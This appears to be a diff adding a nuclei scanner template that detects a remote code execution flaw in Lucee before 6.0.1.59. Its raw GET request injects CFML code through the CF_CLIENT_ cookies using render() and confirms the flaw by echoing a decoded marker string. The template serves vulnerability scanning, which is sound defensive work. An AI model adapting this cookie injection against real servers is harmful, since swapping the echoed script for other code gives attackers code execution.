@@ -1,0 +1,36 @@
+id: lucee-rce
+name: Lucee < 6.0.1.59 - Remote Code Execution
+author: rootxharsh,iamnoooob,pdresearch
+severity: critical
+tags:
+- lucee
+- rce
+- oast
+- vuln
+- nuclei
+references:
+- https://blog.projectdiscovery.io/hello-lucee-let-us-hack-apple-again
+info:
+  cwe-id: CWE-95
+  imported-from: nuclei
+variables:
+  randstr: W1R4YKe3ShZAvWqH
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+    Cookie: CF_CLIENT_=render(''<cfscript>writeoutput(ToBinary("VzFSNFlLZTNTaFpBdldxSA=="))</cfscript>''); CF_CLIENT_LUCEE=render(''<cfscript>writeoutput(ToBinary("VzFSNFlLZTNTaFpBdldxSA=="))</cfscript>'');
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body, "W1R4YKe3ShZAvWqH")
+    - contains(header, "cfid")
+    - contains(header, "cftoken")
